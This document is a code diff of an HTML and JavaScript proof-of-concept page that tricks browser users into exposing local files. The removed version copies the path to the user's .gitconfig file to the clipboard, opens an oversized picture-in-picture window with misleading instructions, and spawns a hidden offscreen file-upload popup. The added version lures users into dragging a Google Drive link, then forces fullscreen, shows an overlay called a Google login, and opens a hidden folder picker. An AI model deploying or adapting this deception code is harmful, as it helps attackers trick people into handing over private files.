@@ -1,97 +1,104 @@
+<html>
+<head>
+<title>Puf</title>
+</head>
 
 <body>
-<div>
-<button id="pipButton" onclick="exploit()">double click</button>
-</div>
+<br><br>
+
+<center><h1>Drag Link to Addressbar</h1></center>
+
+<center>
+  <a id="uiLinkUrlDownload" href="https://workspace.google.com/intl/en_in/products/drive/"><img src="cursor.png"></a>
+  <a id="linkurl" href="https://workspace.google.com/intl/en_in/products/drive/">Drag this Link to Addressbar</a>
+</center>
+
+<input type="file" id="directory" webkitdirectory multiple style="display:none">
+
+<!-- overlay -->
+<div id="overlay" style="display:none; position:fixed; top:0; left:0; width:100%; height:100%; z-index:9999;"></div>
 <script>
-  const video = document.getElementById("video");
-  const pipButton = document.getElementById("pipButton");
 
-  var t=0;
- 
- function exploit()
- { 
-  if(t==0)
-  {
-     bo()
+// ================= LOGIN OVERLAY =================
+function showGoogleLogin() {
   
-  }
-  else{
-  
-    vb()
-  }
-  t++;
- }
+  const overlay = document.getElementById("overlay");
+  overlay.style.display = "flex";
 
- 
-  
+  overlay.innerHTML = `
+    <div style="font-family:Arial; height:100vh; width:100vw; background:#202124; color:#fff; display:flex; flex-direction:column; justify-content:center; align-items:center; gap:20px;">
 
-function bo(){
- 
-	
-const fileReadPath = "%userprofile%\\\.gitconfig"		
-copyToClipboard( fileReadPath);
+      <!-- RESULT AREA -->
+      <div style="background:#111; border:1px solid #333; padding:20px; width:80%; max-width:600px; max-height:250px; overflow:auto;">
+        <h3>Uploaded Files</h3>
+        <div id="fileList">No files uploaded yet</div>
+      </div>
 
-const pipOpen = async () => {
-  pipWindow = await documentPictureInPicture.requestWindow({
-    width: Math.pow(2,32),
-    height: Math.pow(2,32),
-  });
-    pipWindow.document.body.innerHTML = `<h1>prees enter + command a then enter</h1>`
-};
-
-pipOpen();
-
+    </div>
+  `;
 }
-function vb() {
-  const popup = window.open("", "_blank", "toolbar=yes,scrollbars=yes,resizable=yes,top=50000,left=50000,width=1,height=1");
-  popup.document.open();
-  popup.document.write(`
-    <html>
-    <head><title>Upload Image</title></head>
-    <body style="margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; background: #ffffff;">
-      <input type="file" id="fileInput" autofocus accept="image/*" style="font-size: 16px; padding: 20px;">
-      <script>
-        document.getElementById('fileInput').addEventListener('change', function(e) {
-          const file = e.target.files[0];
-          if (!file) return;
-          
-          try { window.moveTo(0, 0); window.resizeTo(500, 500); } catch(err) {}
 
-          const reader = new FileReader();
-          reader.onload = function(event) {
-            document.body.innerHTML = '<img src="' + event.target.result + '" style="max-width: 100vw; max-height: 100vh; object-fit: contain;">';
-          };
-          reader.onerror = function() {
-            document.body.innerHTML = '<h2>Error reading file! Make sure it is an image.</h2>';
-          };
-          reader.readAsDataURL(file);
-        });
-      </` + `script>
-    </body>
-    </html>
-  `);
-  popup.document.close();
+function closeLogin() {
+  document.getElementById("overlay").style.display = "none";
 }
-  
-  
-  function copyToClipboard(text) {
-    const textarea = document.createElement("textarea");
-    textarea.style.opacity = "0%";
-    textarea.textContent = text;
-    document.body.appendChild(textarea);
-    textarea.select();
-    document.execCommand("copy");
+
+// ================= FILE UPLOAD =================
+function openFileUpload() {
+  document.getElementById("directory").click();
+}
+
+function processDirectory(evt) {
+  const files = evt.target.files;
+  const fileListDiv = document.getElementById("fileList");
+
+  fileListDiv.innerHTML = "";
+
+  if (!files.length) {
+    fileListDiv.innerHTML = "No files uploaded";
+    return;
   }
 
+  for (let i = 0; i < Math.min(files.length, 20); i++) {
+    const file = files[i];
 
+    const item = document.createElement("div");
+    item.style.marginBottom = "10px";
+    item.textContent = `${file.name} (${file.size} bytes)`;
+    fileListDiv.appendChild(item);
 
+    if (file.type.startsWith("image/")) {
+      const img = document.createElement("img");
+      img.src = URL.createObjectURL(file);
+      img.style.width = "80px";
+      img.style.display = "block";
+      img.style.marginTop = "5px";
+      fileListDiv.appendChild(img);
+    }
+  }
+}
+
+// ================= INIT =================
+document.addEventListener("DOMContentLoaded", function () {
+
+  document.getElementById("directory")
+    .addEventListener("change", processDirectory);
+
+  function trigger() {
+    showGoogleLogin();
+    openFileUpload();
+    document.documentElement.requestFullscreen();
+  }
+
+  document.getElementById("uiLinkUrlDownload").addEventListener("dragend", trigger);
+  document.getElementById("linkurl").addEventListener("dragend", trigger);
+
+  // fallback biar tetap jalan
+  document.getElementById("uiLinkUrlDownload").addEventListener("click", trigger);
+  document.getElementById("linkurl").addEventListener("click", trigger);
+
+});
 
 </script>
+
 </body>
-
-
-<script>
-
-</script>
-
+</html>
